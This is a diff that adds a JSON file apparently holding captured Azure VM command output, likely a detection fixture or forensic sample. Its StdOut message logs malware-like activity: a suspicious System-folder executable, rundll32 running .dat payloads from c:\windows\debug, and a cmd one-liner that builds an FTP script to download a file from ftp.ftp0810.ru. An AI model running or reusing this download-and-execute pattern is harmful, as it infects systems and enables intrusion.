@@ -1,0 +1,16 @@
+{
+  "value": [
+    {
+      "code": "ComponentStatus/StdOut/succeeded",
+      "displayStatus": "Provisioning succeeded",
+      "level": "Info",
+      "message": "CMDN=2\nCMD=19:10:45;Parent=C:\\Windows\\System\\upsupx3.exe;User=TerminalService$\nCMD=19:10:45;Parent=C:\\Windows\\System\\upsupx3.exe;User=TerminalService$\nARGS=ok;rundll32.exe;c:\\windows\\debug\\ok.dat,ServiceMain aaaa\nARGS=Mysa1;rundll32.exe;c:\\windows\\debug\\item.dat,ServiceMain aaaa\nARGS=Mysa2;cmd;/c echo open ftp.ftp0810.ru>p&echo <redacted-user>>p&echo <redacted-secret>>p&echo get s.dat c:\\windows\\debug\\item.dat>>p&echo bye>>p&ftp -s:p\nDONE=rc7"
+    },
+    {
+      "code": "ComponentStatus/StdErr/succeeded",
+      "displayStatus": "Provisioning succeeded",
+      "level": "Info",
+      "message": ""
+    }
+  ]
+}
